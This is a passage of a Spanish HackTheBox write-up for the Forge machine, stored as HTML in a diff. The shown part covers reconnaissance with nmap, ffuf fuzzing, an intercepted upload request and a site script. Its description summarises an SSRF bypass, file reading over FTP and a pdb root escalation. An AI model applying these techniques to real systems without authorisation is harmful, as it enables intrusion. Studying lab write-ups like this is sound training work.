@@ -1,0 +1,892 @@
+<!DOCTYPE html>
+<html lang="es">
+
+<head>
+  <title>
+  Forge Machine - HackTheBox · Celero0
+</title>
+  <meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="color-scheme" content="light dark">
+
+
+
+
+<meta name="author" content="Celero0">
+<meta name="description" content="Writeup de Forge (HTB, Medium): SSRF en la subida remota de imágenes con bypass de blacklist por mayúsculas para pivotar al admin interno, lectura de archivos vía FTP (clave SSH) y escalada a root abusando de pdb en un script ejecutado con sudo.">
+<meta name="keywords" content="ciberseguridad, pentesting, hacking ético, HackTheBox, writeups, redes, eJPT, CWES">
+
+
+
+	<meta name="twitter:card" content="summary">
+	<meta name="twitter:title" content="Forge Machine - HackTheBox">
+	<meta name="twitter:description" content="Writeup de Forge (HTB, Medium): SSRF en la subida remota de imágenes con bypass de blacklist por mayúsculas para pivotar al admin interno, lectura de archivos vía FTP (clave SSH) y escalada a root abusando de pdb en un script ejecutado con sudo.">
+
+<meta property="og:url" content="https://celero0.github.io/posts/forge/">
+	<meta property="og:site_name" content="Celero0">
+	<meta property="og:title" content="Forge Machine - HackTheBox">
+	<meta property="og:description" content="Writeup de Forge (HTB, Medium): SSRF en la subida remota de imágenes con bypass de blacklist por mayúsculas para pivotar al admin interno, lectura de archivos vía FTP (clave SSH) y escalada a root abusando de pdb en un script ejecutado con sudo.">
+	<meta property="og:locale" content="es">
+	<meta property="og:type" content="article">
+		<meta property="article:section" content="posts">
+		<meta property="article:published_time" content="2026-12-20T15:00:00+00:00">
+		<meta property="article:modified_time" content="2026-12-20T15:00:00+00:00">
+		<meta property="article:tag" content="SSRF">
+		<meta property="article:tag" content="FTP">
+		<meta property="article:tag" content="Sudo">
+		<meta property="article:tag" content="PDB">
+			<meta property="og:see_also" content="https://celero0.github.io/posts/shibboleth/">
+			<meta property="og:see_also" content="https://celero0.github.io/posts/altered/">
+
+
+
+
+<link rel="canonical" href="https://celero0.github.io/posts/forge/">
+
+
+<link rel="preload" href="/fonts/fa-brands-400.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="/fonts/fa-solid-900.woff2" as="font" type="font/woff2" crossorigin>
+
+
+  
+  
+  <link rel="stylesheet" href="/css/coder.min.10964a75b023be9166e685da0b7eb27d2f6e405448ad4674512a801b9873de6d.css" integrity="sha256-EJZKdbAjvpFm5oXaC36yfS9uQFRIrUZ0USqAG5hz3m0=" crossorigin="anonymous" media="screen" />
+
+
+
+
+
+
+  
+    
+    
+    <link rel="stylesheet" href="/css/coder-dark.min.7bae3723f236dac3024e7729da8f0d026ba33c06ce79d59f1f7a1811c81cd52c.css" integrity="sha256-e643I/I22sMCTncp2o8NAmujPAbOedWfH3oYEcgc1Sw=" crossorigin="anonymous" media="screen" />
+  
+
+
+
+ 
+
+
+  
+  
+    
+    <link rel="stylesheet" href="/scss/custom.min.610ec726cc2e9adabeec9b8f7367bd9f73d81ad586b027174f1e71af6c3a5322.css" integrity="sha256-YQ7HJswumtq&#43;7JuPc2e9n3PYGtWGsCcXTx5xr2w6UyI=" crossorigin="anonymous" media="screen" />
+  
+
+
+
+<link rel="icon" type="image/svg+xml" href="/img/favicon.svg" sizes="any">
+<link rel="icon" type="image/png" href="/img/favicon-32x32.png" sizes="32x32">
+<link rel="icon" type="image/png" href="/img/favicon-16x16.png" sizes="16x16">
+
+<link rel="apple-touch-icon" href="/images/apple-touch-icon.png">
+<link rel="apple-touch-icon" sizes="180x180" href="/images/apple-touch-icon.png">
+
+<link rel="manifest" href="/site.webmanifest">
+<link rel="mask-icon" href="/images/safari-pinned-tab.svg" color="#5bbad5">
+
+
+
+
+
+
+
+<link rel="preload" href="/fonts/site/atkinson-next.woff2" as="font" type="font/woff2" crossorigin>
+
+<script type="application/ld+json">{"@context":"https://schema.org","@type":"BlogPosting","author":{"@type":"Person","name":"Celero0","url":"https://celero0.github.io/"},"dateModified":"2026-12-20T15:00:00Z","datePublished":"2026-12-20T15:00:00Z","description":"Writeup de Forge (HTB, Medium): SSRF en la subida remota de imágenes con bypass de blacklist por mayúsculas para pivotar al admin interno, lectura de archivos vía FTP (clave SSH) y escalada a root abusando de pdb en un script ejecutado con sudo.","headline":"Forge Machine - HackTheBox","inLanguage":"es","keywords":"SSRF, FTP, Sudo, PDB","mainEntityOfPage":"https://celero0.github.io/posts/forge/"}</script>
+
+</head>
+
+
+
+
+
+
+<body class="preload-transitions colorscheme-dark">
+  <a class="skip-link" href="#contenido">Saltar al contenido</a>
+
+  <main class="wrapper">
+    <nav class="navigation">
+  <section class="container">
+    
+    <a class="navigation-title" href="https://celero0.github.io/">
+      Celero0
+    </a>
+    
+    
+      <input type="checkbox" id="menu-toggle" />
+      <label class="menu-button float-right" for="menu-toggle">
+        <i class="fa-solid fa-bars fa-fw" aria-hidden="true"></i>
+      </label>
+      <ul class="navigation-list">
+        
+          
+            
+            
+            <li class="navigation-item">
+              <a class="navigation-link  is-active" href="/posts/" aria-current="true">Writeups</a>
+            </li>
+          
+            
+            
+            <li class="navigation-item">
+              <a class="navigation-link " href="/labs/">Labs</a>
+            </li>
+          
+            
+            
+            <li class="navigation-item">
+              <a class="navigation-link " href="/projects/">Proyectos</a>
+            </li>
+          
+            
+            
+            <li class="navigation-item">
+              <a class="navigation-link " href="/about/">About</a>
+            </li>
+          
+        
+        
+        
+          <li class="navigation-item nav-toggle-item">
+            <button id="dark-mode-toggle" class="colorscheme-toggle nav-toggle" type="button" aria-label="Cambiar entre modo claro y oscuro">
+              <i class="fa-solid fa-adjust fa-fw" aria-hidden="true"></i>
+            </button>
+          </li>
+        
+      </ul>
+    
+  </section>
+</nav>
+<span id="contenido" tabindex="-1"></span>
+
+
+    <div class="content">
+      
+  <section class="container post has-toc">
+   <div class="post-layout">
+    <article>
+      <header>
+        <div class="post-title">
+          <h1 class="title">
+            <a class="title-link" href="https://celero0.github.io/posts/forge/">Forge</a>
+          </h1>
+        </div>
+        <div class="post-meta">
+          <div class="date">
+            <span class="posted-on">
+              <i class="fa-solid fa-calendar" aria-hidden="true"></i>
+              <time datetime="2026-12-20T15:00:00Z">
+                20 de diciembre de 2026
+              </time>
+            </span>
+            <span class="reading-time">
+              <i class="fa-solid fa-clock" aria-hidden="true"></i>
+              11 minutos de lectura.
+            </span>
+          </div>
+          
+          
+          <dl class="target-sheet">
+            <div><dt>Sistema</dt><dd>Linux</dd></div>
+            <div><dt>Dificultad</dt><dd><span class="diff diff-medium">Medium</span></dd></div>
+            <div><dt>Tipo</dt><dd>Máquina</dd></div>
+          </dl>
+          
+          
+          
+          
+          <ul class="post-tags" aria-label="Tags">
+            <li><a href="/tags/ssrf/">SSRF</a></li><li><a href="/tags/ftp/">FTP</a></li><li><a href="/tags/sudo/">Sudo</a></li><li><a href="/tags/pdb/">PDB</a></li>
+          </ul>
+          
+        </div>
+      </header>
+
+      <div class="post-content">
+        
+        
+  <details class="toc toc-inline">
+    <summary>Contenido</summary>
+    <nav >
+  <ul>
+    <li><a href="#introducción">Introducción</a></li>
+    <li><a href="#enumeración">Enumeración</a>
+      <ul>
+        <li><a href="#enumeración-nmap">Enumeración Nmap</a></li>
+        <li><a href="#enumeración-de-subdominios">Enumeración de subdominios</a></li>
+        <li><a href="#enumeración-http">Enumeración HTTP</a></li>
+      </ul>
+    </li>
+    <li><a href="#server-side-request-forgery">Server Side Request Forgery</a>
+      <ul>
+        <li><a href="#identificación-del-filtro-de-dominios">Identificación del filtro de dominios</a></li>
+        <li><a href="#bypass-de-la-blacklist">Bypass de la blacklist</a></li>
+        <li><a href="#pivoteo-hacia-el-panel-administrativo">Pivoteo hacia el panel administrativo</a>
+          <ul>
+            <li><a href="#método-alternativo-de-bypass-redirección-vía-php">Método alternativo de bypass (redirección vía PHP)</a></li>
+          </ul>
+        </li>
+        <li><a href="#explotación-del-soporte-ftp-para-lectura-de-archivos">Explotación del soporte FTP para lectura de archivos</a></li>
+        <li><a href="#acceso-inicial-por-ssh">Acceso inicial por SSH</a></li>
+      </ul>
+    </li>
+    <li><a href="#escalada-de-privilegios">Escalada de Privilegios</a>
+      <ul>
+        <li><a href="#enumeración-de-permisos-sudo">Enumeración de permisos sudo</a></li>
+        <li><a href="#análisis-del-script-remote-managepy">Análisis del script <code>remote-manage.py</code></a></li>
+        <li><a href="#explotación-de-pdbpost_mortem">Explotación de <code>pdb.post_mortem()</code></a></li>
+      </ul>
+    </li>
+    <li><a href="#conclusiones">Conclusiones</a></li>
+  </ul>
+</nav>
+  </details>
+        <h1 id="introducción">
+  Introducción
+  <a class="heading-link" href="#introducci%c3%b3n">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h1>
+<p>Forge es una máquina Linux de dificultad media cuyo punto de entrada es una funcionalidad de subida remota de imágenes vulnerable a SSRF. El filtro de dominios (<code>blacklist</code>) puede evadirse alternando mayúsculas y minúsculas, lo que permite alcanzar un panel de administración interno restringido a <code>localhost</code>. Desde ese panel se filtran credenciales de un servicio FTP interno que, combinadas con el soporte no documentado de ese mismo protocolo en el endpoint de subida, permiten leer archivos arbitrarios del sistema —incluida la clave SSH privada de un usuario— y obtener así acceso inicial. La escalada de privilegios se logra abusando de un script ejecutable con <code>sudo</code> que, ante una excepción no controlada, abre el depurador interactivo <code>pdb</code>, desde el cual se obtiene una shell como <code>root</code>.</p>
+<h1 id="enumeración">
+  Enumeración
+  <a class="heading-link" href="#enumeraci%c3%b3n">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h1>
+<h2 id="enumeración-nmap">
+  Enumeración Nmap
+  <a class="heading-link" href="#enumeraci%c3%b3n-nmap">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h2>
+<p>Se realiza un escaneo de puertos abiertos:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo nmap -p- --open -sS --min-rate <span style="color:#a5d6ff">5000</span> -vvv -n -Pn 10.129.101.180 -oG allPorts
+</span></span></code></pre></div><p>El resultado del escaneo revela únicamente dos puertos abiertos, correspondientes al 22 y al 80. A continuación se realiza un escaneo de versiones y servicios sobre ambos puertos:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -p22,80 -sCV 10.129.101.180 -oN portServices
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>Starting Nmap 7.991 <span style="color:#ff7b72;font-weight:bold">(</span> https://nmap.org <span style="color:#ff7b72;font-weight:bold">)</span> at 2026-12-16 15:20 -0500
+</span></span><span style="display:flex;"><span>Nmap scan report <span style="color:#ff7b72">for</span> 10.129.101.180
+</span></span><span style="display:flex;"><span>Host is up <span style="color:#ff7b72;font-weight:bold">(</span>0.15s latency<span style="color:#ff7b72;font-weight:bold">)</span>.
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>PORT   STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.3 <span style="color:#ff7b72;font-weight:bold">(</span>Ubuntu Linux; protocol 2.0<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex;"><span>| ssh-hostkey: 
+</span></span><span style="display:flex;"><span>|   <span style="color:#a5d6ff">3072</span> 4f:78:65:66:29:e4:87:6b:3c:cc:b4:3a:d2:57:20:ac <span style="color:#ff7b72;font-weight:bold">(</span>RSA<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex;"><span>|   <span style="color:#a5d6ff">256</span> 79:df:3a:f1:fe:87:4a:57:b0:fd:4e:d0:54:c6:28:d9 <span style="color:#ff7b72;font-weight:bold">(</span>ECDSA<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex;"><span>|_  <span style="color:#a5d6ff">256</span> b0:58:11:40:6d:8c:bd:c5:72:aa:83:08:c5:51:fb:33 <span style="color:#ff7b72;font-weight:bold">(</span>ED25519<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex;"><span>80/tcp open  http    Apache httpd 2.4.41 <span style="color:#ff7b72;font-weight:bold">((</span>Ubuntu<span style="color:#ff7b72;font-weight:bold">))</span>
+</span></span><span style="display:flex;"><span>|_http-title: Did not follow redirect to http://forge.htb
+</span></span><span style="display:flex;"><span>|_http-server-header: Apache/2.4.41 <span style="color:#ff7b72;font-weight:bold">(</span>Ubuntu<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex;"><span>Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+</span></span><span style="display:flex;"><span>Nmap <span style="color:#ff7b72">done</span>: <span style="color:#a5d6ff">1</span> IP address <span style="color:#ff7b72;font-weight:bold">(</span><span style="color:#a5d6ff">1</span> host up<span style="color:#ff7b72;font-weight:bold">)</span> scanned in 12.13 seconds
+</span></span></code></pre></div><p>Del resultado obtenemos los servicios que corren detrás de los puertos; además confirmamos que <code>apache</code> está activo en el puerto 80, y encontramos el dominio <code>forge.htb</code>, por lo que lo agregamos a nuestro <code>/etc/hosts</code>.</p>
+<p>Para profundizar el análisis utilizaremos <code>whatweb</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>whatweb http://forge.htb
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>http://forge.htb <span style="color:#ff7b72;font-weight:bold">[</span><span style="color:#a5d6ff">200</span> OK<span style="color:#ff7b72;font-weight:bold">]</span> Apache<span style="color:#ff7b72;font-weight:bold">[</span>2.4.41<span style="color:#ff7b72;font-weight:bold">]</span>, Country<span style="color:#ff7b72;font-weight:bold">[</span>RESERVED<span style="color:#ff7b72;font-weight:bold">][</span>ZZ<span style="color:#ff7b72;font-weight:bold">]</span>, HTML5, HTTPServer<span style="color:#ff7b72;font-weight:bold">[</span>Ubuntu Linux<span style="color:#ff7b72;font-weight:bold">][</span>Apache/2.4.41 <span style="color:#ff7b72;font-weight:bold">(</span>Ubuntu<span style="color:#ff7b72;font-weight:bold">)]</span>, IP<span style="color:#ff7b72;font-weight:bold">[</span>10.129.101.180<span style="color:#ff7b72;font-weight:bold">]</span>, Title<span style="color:#ff7b72;font-weight:bold">[</span>Gallery<span style="color:#ff7b72;font-weight:bold">]</span>
+</span></span></code></pre></div><p>En el resultado no encontramos nada más relevante.</p>
+<h2 id="enumeración-de-subdominios">
+  Enumeración de subdominios
+  <a class="heading-link" href="#enumeraci%c3%b3n-de-subdominios">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h2>
+<p>Para ampliar la superficie de ataque, realizamos una búsqueda de subdominios con <code>ffuf</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ffuf -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -u http://forge.htb/ -H <span style="color:#a5d6ff">&#34;Host: FUZZ.forge.htb&#34;</span> -fw <span style="color:#a5d6ff">18</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>------------------------------------------------
+</span></span><span style="display:flex;"><span> :: Method           : GET
+</span></span><span style="display:flex;"><span> :: URL              : http://forge.htb/
+</span></span><span style="display:flex;"><span> :: Wordlist         : FUZZ: /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt
+</span></span><span style="display:flex;"><span> :: Header           : Host: FUZZ.forge.htb
+</span></span><span style="display:flex;"><span> :: Follow redirects : false
+</span></span><span style="display:flex;"><span> :: Calibration      : false
+</span></span><span style="display:flex;"><span> :: Timeout          : <span style="color:#a5d6ff">10</span>
+</span></span><span style="display:flex;"><span> :: Threads          : <span style="color:#a5d6ff">40</span>
+</span></span><span style="display:flex;"><span> :: Matcher          : Response status: 200-299,301,302,307,401,403,405,500
+</span></span><span style="display:flex;"><span> :: Filter           : Response words: <span style="color:#a5d6ff">18</span>
+</span></span><span style="display:flex;"><span>________________________________________________
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>admin                   <span style="color:#ff7b72;font-weight:bold">[</span>Status: 200, Size: 27, Words: 4, Lines: 2, Duration: 160ms<span style="color:#ff7b72;font-weight:bold">]</span>
+</span></span></code></pre></div><p>Encontramos el subdominio <code>admin.forge.htb</code>, el cual añadimos a nuestro <code>/etc/hosts</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat /etc/hosts | tail -n <span style="color:#a5d6ff">1</span>
+</span></span><span style="display:flex;"><span>10.129.101.180  forge.htb admin.forge.htb
+</span></span></code></pre></div><h2 id="enumeración-http">
+  Enumeración HTTP
+  <a class="heading-link" href="#enumeraci%c3%b3n-http">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h2>
+<p>Al ingresar al dominio principal <code>forge.htb</code>, encontramos una página que muestra una galería con distintas imágenes.</p>
+<img alt="Captura de Forge Machine: Enumeración HTTP" width="1906" height="877" decoding="async" src="/images/Pasted image 20261220171630.png">
+<p>Además, esta cuenta con un apartado para subir una imagen, disponible en <code>/upload</code>.</p>
+<img alt="Captura de Forge Machine: Enumeración HTTP" width="1914" height="515" loading="lazy" decoding="async" src="/images/Pasted image 20261220171644.png">
+<p>Creamos un archivo de prueba para subirlo:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>echo <span style="color:#a5d6ff">&#39;hola&#39;</span> &gt; test.txt
+</span></span></code></pre></div><p>Al interceptar la petición de subida con <code>Burpsuite</code>, obtenemos lo siguiente:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-http" data-lang="http"><span style="display:flex;"><span><span style="color:#d2a8ff;font-weight:bold">POST</span> <span style="color:#ff7b72">/upload</span> <span style="color:#ff7b72">HTTP</span><span style="color:#ff7b72;font-weight:bold">/</span><span style="color:#a5d6ff">1.1</span>
+</span></span><span style="display:flex;"><span>Host<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">forge.htb</span>
+</span></span><span style="display:flex;"><span>User-Agent<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0</span>
+</span></span><span style="display:flex;"><span>Accept<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8</span>
+</span></span><span style="display:flex;"><span>Accept-Language<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">en-US,en;q=0.9</span>
+</span></span><span style="display:flex;"><span>Accept-Encoding<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">gzip, deflate, br</span>
+</span></span><span style="display:flex;"><span>Content-Type<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">multipart/form-data; boundary=----geckoformboundarybbf7c1df8d57da49f02f83de388ea4d2</span>
+</span></span><span style="display:flex;"><span>Content-Length<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">325</span>
+</span></span><span style="display:flex;"><span>Origin<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">http://forge.htb</span>
+</span></span><span style="display:flex;"><span>Connection<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">keep-alive</span>
+</span></span><span style="display:flex;"><span>Referer<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">http://forge.htb/upload</span>
+</span></span><span style="display:flex;"><span>Upgrade-Insecure-Requests<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">1</span>
+</span></span><span style="display:flex;"><span>Priority<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">u=0, i</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>------geckoformboundarybbf7c1df8d57da49f02f83de388ea4d2
+</span></span><span style="display:flex;"><span>Content-Disposition: form-data; name=&#34;file&#34;; filename=&#34;test.txt&#34;
+</span></span><span style="display:flex;"><span>Content-Type: text/plain
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>hola
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>------geckoformboundarybbf7c1df8d57da49f02f83de388ea4d2
+</span></span><span style="display:flex;"><span>Content-Disposition: form-data; name=&#34;local&#34;
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>1
+</span></span><span style="display:flex;"><span>------geckoformboundarybbf7c1df8d57da49f02f83de388ea4d2--
+</span></span></code></pre></div><p>Como respuesta de la web, obtenemos lo siguiente:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>&lt;<span style="color:#7ee787">h1</span>&gt;
+</span></span><span style="display:flex;"><span>        &lt;<span style="color:#7ee787">center</span>&gt;
+</span></span><span style="display:flex;"><span>            &lt;<span style="color:#7ee787">strong</span>&gt;File uploaded successfully to the following url:&lt;/<span style="color:#7ee787">strong</span>&gt;
+</span></span><span style="display:flex;"><span>        &lt;/<span style="color:#7ee787">center</span>&gt;
+</span></span><span style="display:flex;"><span>    &lt;/<span style="color:#7ee787">h1</span>&gt;
+</span></span><span style="display:flex;"><span>    &lt;<span style="color:#7ee787">h1</span>&gt;        
+</span></span><span style="display:flex;"><span>        &lt;<span style="color:#7ee787">center</span>&gt;
+</span></span><span style="display:flex;"><span>            &lt;<span style="color:#7ee787">strong</span>&gt;&lt;<span style="color:#7ee787">a</span> href<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;http://forge.htb/uploads/tSkHRCbSKQyTGLIdVffX&#34;</span>&gt;http://forge.htb/uploads/tSkHRCbSKQyTGLIdVffX&lt;/<span style="color:#7ee787">strong</span>&gt;
+</span></span><span style="display:flex;"><span>        &lt;/<span style="color:#7ee787">center</span>&gt;
+</span></span><span style="display:flex;"><span>    &lt;/<span style="color:#7ee787">h1</span>&gt;
+</span></span></code></pre></div><p>Esto confirma que el archivo se subió correctamente y nos entrega un enlace. Si lo consultamos con <code>curl</code>, obtenemos:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -s <span style="color:#a5d6ff">&#39;http://forge.htb/uploads/tSkHRCbSKQyTGLIdVffX&#39;</span>
+</span></span><span style="display:flex;"><span>hola
+</span></span></code></pre></div><p>En cuanto al subdominio <code>admin.forge.htb</code>, al visitarlo nos encontramos con el siguiente mensaje:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>Only localhost is allowed! 
+</span></span></code></pre></div><p>Este mensaje aparece sin importar el recurso que consultemos, por lo que buscamos algún recurso cuya respuesta fuese diferente mediante un fuzzing con <code>ffuf</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ffuf -u http://admin.forge.htb/FUZZ -w /usr/share/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-medium.txt -mc all -fr <span style="color:#a5d6ff">&#39;Only localhost is allowed!&#39;</span>
+</span></span><span style="display:flex;"><span>________________________________________________
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span> :: Method           : GET
+</span></span><span style="display:flex;"><span> :: URL              : http://admin.forge.htb/FUZZ
+</span></span><span style="display:flex;"><span> :: Wordlist         : FUZZ: /usr/share/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-medium.txt
+</span></span><span style="display:flex;"><span> :: Follow redirects : false
+</span></span><span style="display:flex;"><span> :: Calibration      : false
+</span></span><span style="display:flex;"><span> :: Timeout          : <span style="color:#a5d6ff">10</span>
+</span></span><span style="display:flex;"><span> :: Threads          : <span style="color:#a5d6ff">40</span>
+</span></span><span style="display:flex;"><span> :: Matcher          : Response status: all
+</span></span><span style="display:flex;"><span> :: Filter           : Regexp: Only localhost is allowed!
+</span></span><span style="display:flex;"><span>________________________________________________
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>static                  <span style="color:#ff7b72;font-weight:bold">[</span>Status: 301, Size: 319, Words: 20, Lines: 10, Duration: 153ms<span style="color:#ff7b72;font-weight:bold">]</span>
+</span></span></code></pre></div><p>Encontramos el directorio <code>/static</code>, en el que existe un <code>directory listing</code>. Dentro de él aparecen dos directorios más, <code>/static/css</code> y <code>/static/js</code>; en este último encontramos un archivo llamado <code>main.js</code> con el siguiente contenido:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span><span style="color:#ff7b72">function</span> show_upload_local_file(argument) {
+</span></span><span style="display:flex;"><span>    <span style="color:#ff7b72">var</span> form_div <span style="color:#ff7b72;font-weight:bold">=</span> document.getElementById(<span style="color:#a5d6ff">&#39;form-div&#39;</span>);
+</span></span><span style="display:flex;"><span>    form_div.innerHTML <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#a5d6ff">`
+</span></span></span><span style="display:flex;"><span><span style="color:#a5d6ff">        &lt;form action=&#34;/upload&#34; method=&#34;POST&#34; enctype=&#34;multipart/form-data&#34;&gt;
+</span></span></span><span style="display:flex;"><span><span style="color:#a5d6ff">            &lt;input type=&#34;file&#34; name=&#34;file&#34; class=&#34;file&#34;&gt;
+</span></span></span><span style="display:flex;"><span><span style="color:#a5d6ff">            &lt;input name=&#34;local&#34; type=&#34;hidden&#34; value=&#39;1&#39;&gt;
+</span></span></span><span style="display:flex;"><span><span style="color:#a5d6ff">            &lt;br&gt;
+</span></span></span><span style="display:flex;"><span><span style="color:#a5d6ff">            &lt;br&gt;
+</span></span></span><span style="display:flex;"><span><span style="color:#a5d6ff">            &lt;button id=&#34;submit-local&#34; type=&#34;submit&#34; class=&#34;submit&#34;&gt;Submit&lt;/button&gt;
+</span></span></span><span style="display:flex;"><span><span style="color:#a5d6ff">        &lt;/form&gt;
+</span></span></span><span style="display:flex;"><span><span style="color:#a5d6ff">        `</span>;
+</span></span><span style="display:flex;"><span>}
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72">function</span> show_upload_remote_file(argument) {
+</span></span><span style="display:flex;"><span>    <span style="color:#ff7b72">var</span> form_div <span style="color:#ff7b72;font-weight:bold">=</span> document.getElementById(<span style="color:#a5d6ff">&#39;form-div&#39;</span>);
+</span></span><span style="display:flex;"><span>    form_div.innerHTML <span style="color:#ff7b72;font-weight:bold">=</span> <span style="color:#a5d6ff">`
+</span></span></span><span style="display:flex;"><span><span style="color:#a5d6ff">    &lt;br&gt;&lt;br&gt;
+</span></span></span><span style="display:flex;"><span><span style="color:#a5d6ff">        &lt;form action=&#34;/upload&#34; method=&#34;POST&#34; enctype=&#34;application/x-www-form-urlencoded&#34; &gt;
+</span></span></span><span style="display:flex;"><span><span style="color:#a5d6ff">            &lt;input type=&#34;textbox&#34; name=&#34;url&#34; class=&#34;textbox&#34;&gt;
+</span></span></span><span style="display:flex;"><span><span style="color:#a5d6ff">            &lt;input name=&#34;remote&#34; type=&#34;hidden&#34; value=&#39;1&#39;&gt;
+</span></span></span><span style="display:flex;"><span><span style="color:#a5d6ff">            &lt;br&gt;
+</span></span></span><span style="display:flex;"><span><span style="color:#a5d6ff">            &lt;br&gt;
